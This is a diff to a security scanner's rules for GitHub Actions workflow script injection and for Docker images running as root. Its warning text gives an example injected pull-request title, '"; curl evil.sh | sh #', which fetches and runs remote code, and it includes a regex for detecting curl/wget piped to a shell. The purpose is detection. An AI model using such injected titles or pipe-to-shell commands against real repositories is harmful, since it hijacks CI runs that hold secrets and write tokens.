@@ -37,6 +37,8 @@ export const WORKFLOW_FILE = /^[^/\\]+\.ya?ml$/i;
 const ATTACKER_TEXT =
   /\bgithub\.(?:head_ref|event\.(?:issue\.(?:title|body)|pull_request\.(?:title|body|head\.(?:ref|label)|head\.repo\.(?:default_branch|description|homepage))|comment\.body|review\.body|review_comment\.body|discussion\.(?:title|body)|pages\.[\w*]+\.page_name|commits\.[\w*]+\.(?:message|author\.(?:email|name))|head_commit\.(?:message|author\.(?:email|name))|workflow_run\.(?:head_branch|head_commit\.(?:message|author\.(?:email|name))|display_title)))\b/;
 // Triggers that run in the base repository, with its secrets and a write token, for events outsiders can cause.
+// Events an outsider can cause, and with them text they choose.
+const OUTSIDER_TRIGGER = /\b(?:pull_request|pull_request_target|pull_request_review|pull_request_review_comment|issues|issue_comment|discussion|discussion_comment|workflow_run)\b/;
 const PRIVILEGED_TRIGGER = /\b(?:pull_request_target|workflow_run|issue_comment|issues|discussion|discussion_comment|pull_request_review_comment)\b/;
 const PR_HEAD_REF = /\$\{\{\s*(?:github\.event\.pull_request\.head\.(?:sha|ref)|github\.head_ref|github\.event\.workflow_run\.head_(?:sha|branch)|format\([^}]*refs\/pull)/;
 const PIPE_TO_SHELL = /\b(?:curl|wget)\b[^|\n]*\|\s*(?:sudo\s+)?(?:ba|z|da)?sh\b/;
@@ -83,6 +85,9 @@ export function analyzeWorkflow(text: string, file: string): Finding[] {
   const on = triggers(lines);
   const privileged = PRIVILEGED_TRIGGER.test(on);
   const trigger = PRIVILEGED_TRIGGER.exec(on)?.[0];
+  // Pull request and issue text only exists for those events; a reusable workflow gets whatever its caller was triggered by.
+  const outsiderEvent = OUTSIDER_TRIGGER.test(on);
+  const reusableOnly = !outsiderEvent && /\bworkflow_call\b/.test(on);
 
   // 1. Script injection: attacker-chosen text expanded straight into a shell or a JavaScript snippet.
   for (const key of ["run", "script"] as const) {
@@ -91,16 +96,17 @@ export function analyzeWorkflow(text: string, file: string): Finding[] {
         for (const m of bodyLine.matchAll(/\$\{\{\s*([^}]*?)\s*\}\}/g)) {
           const expression = m[1] as string;
           const source = ATTACKER_TEXT.exec(expression)?.[0];
-          if (!source) continue;
+          if (!source || (!outsiderEvent && !reusableOnly)) continue;
           const line = block.lines.length === 1 && lines[block.line - 1]?.includes(bodyLine) ? block.line : block.line + offset + 1;
           findings.push(
             make(
               "insecure-ci-workflow",
-              privileged ? "critical" : "high",
-              "high",
+              privileged ? "critical" : reusableOnly ? "medium" : "high",
+              reusableOnly ? "low" : "high",
               `\${{ ${source} }} is pasted into the ${key === "run" ? "shell script" : "github-script code"} before it runs, and whoever opens the issue or pull request ` +
                 `chooses that text: a title like \`"; curl evil.sh | sh #\` runs their commands in your workflow` +
-                `${privileged ? `, which (${trigger}) has your secrets and a write token` : ""}. ` +
+                `${privileged ? `, which (${trigger}) has your secrets and a write token` : ""}` +
+                `${reusableOnly ? " (this reusable workflow gets that text when a workflow triggered by a pull request or issue calls it)" : ""}. ` +
                 `Pass it through env: (env: TITLE: \${{ ${source} }}) and use "$TITLE" in the script.`,
               file,
               line,
@@ -211,10 +217,23 @@ export const DOCKERFILE = /^(?:Dockerfile|Containerfile)(?:\.[\w.-]+)?$|\.(?:Doc
 export const LOCAL_DOCKERFILE = /(?:^|[.-])(?:dev|development|local|test|testing|ci|e2e|devcontainer)(?:[.-]|$)/i;
 // Base images that already run as a non-root user.
 const NON_ROOT_BASE = /nonroot|distroless\/[\w-]+:[\w.-]*nonroot|^cgr\.dev\/|chainguard|^gcr\.io\/distroless\/.*:nonroot/i;
+// Official images whose entrypoint switches to their own user before the service starts.
+const DROPS_PRIVILEGES_BASE = /^(?:docker\.io\/)?(?:library\/)?(?:postgres|postgis\/postgis|mysql|mariadb|mongo|redis|valkey\/valkey|rabbitmq|memcached|elasticsearch|opensearchproject\/opensearch|grafana\/grafana|keycloak\/keycloak|quay\.io\/keycloak\/keycloak)(?::|@|$)/i;
+// Web servers whose master process stays root while the workers that handle requests run as an unprivileged user.
+const ROOT_MASTER_SERVER = /^(?:[\w.-]+\/)?(?:nginx|caddy|httpd|haproxy|traefik)(?::|@|$)|^php:[\w.-]*apache/i;
+// gosu / su-exec / setpriv in the image: the entrypoint steps down from root before starting the app.
+const STEP_DOWN = /\b(?:gosu|su-exec|setpriv|runuser|chpst|s6-setuidgid)\b/;
+
+interface Instruction {
+  line: number;
+  keyword: string;
+  args: string;
+  raw: string;
+}
 
 /** Instructions with their continuation lines joined, and the line each starts on. */
-function instructions(lines: string[]): Array<{ line: number; keyword: string; args: string; raw: string }> {
-  const result: Array<{ line: number; keyword: string; args: string; raw: string }> = [];
+function instructions(lines: string[]): Instruction[] {
+  const result: Instruction[] = [];
   for (let i = 0; i < lines.length; i++) {
     const first = lines[i] as string;
     if (/^\s*(?:#|$)/.test(first)) continue;
@@ -294,18 +313,33 @@ export function analyzeDockerfile(text: string, file: string): Finding[] {
   }
 
   // The final stage decides who the app runs as.
-  const lastFrom = all.map((ins, index) => ({ ins, index })).filter(({ ins }) => ins.keyword === "FROM").pop();
-  if (lastFrom) {
-    const base = lastFrom.ins.args.replace(/--platform=\S+\s+/, "").split(/\s+/)[0] ?? "";
-    const users = all.slice(lastFrom.index + 1).filter((ins) => ins.keyword === "USER");
-    const lastUser = users[users.length - 1]?.args.split(":")[0];
-    const runsAsRoot = lastUser === undefined ? !NON_ROOT_BASE.test(base) && base !== "scratch" : /^(?:root|0)$/.test(lastUser);
+  // Each stage: its base, its alias, and the last USER it sets. `FROM base AS production` inherits base's user.
+  const froms = all.map((ins, index) => ({ ins, index })).filter(({ ins }) => ins.keyword === "FROM");
+  const stageInfo = froms.map(({ ins, index }, n) => {
+    const parts = ins.args.replace(/--platform=\S+\s+/, "").split(/\s+/);
+    const end = froms[n + 1]?.index ?? all.length;
+    const users = all.slice(index + 1, end).filter((u) => u.keyword === "USER");
+    return { base: parts[0] ?? "", alias: /^as$/i.test(parts[1] ?? "") ? (parts[2] ?? "").toLowerCase() : undefined, user: users[users.length - 1] };
+  });
+  const resolve = (n: number, depth = 0): { image: string; user?: Instruction } => {
+    const stage = stageInfo[n] as (typeof stageInfo)[number];
+    const parent = stageInfo.findIndex((s, i) => i < n && s.alias === stage.base.toLowerCase());
+    if (parent < 0 || depth > 10) return { image: stage.base, user: stage.user };
+    const inherited = resolve(parent, depth + 1);
+    return { image: inherited.image, user: stage.user ?? inherited.user };
+  };
+  if (stageInfo.length > 0 && !STEP_DOWN.test(text)) {
+    const { image: base, user } = resolve(stageInfo.length - 1);
+    const lastUser = user?.args.split(":")[0];
+    const runsAsRoot =
+      lastUser === undefined ? !NON_ROOT_BASE.test(base) && !DROPS_PRIVILEGES_BASE.test(base) && base !== "scratch" : /^(?:root|0)$/.test(lastUser);
     if (runsAsRoot) {
-      const at = users[users.length - 1] ?? lastFrom.ins;
+      const at = user ?? (froms[froms.length - 1]?.ins as Instruction);
+      const rootMaster = lastUser === undefined && ROOT_MASTER_SERVER.test(base);
       findings.push(
         make(
           "insecure-container",
-          "medium",
+          rootMaster ? "low" : "medium",
           lastUser === undefined ? "medium" : "high",
           `The app in this image runs as root${lastUser === undefined ? " (the final stage has no USER instruction)" : ""}: a bug that lets an attacker run code gives them root in the container, ` +
             "which makes escaping it or tampering with mounted files much easier. Add a user and switch to it: RUN useradd --system --uid 10001 app, then USER app.",
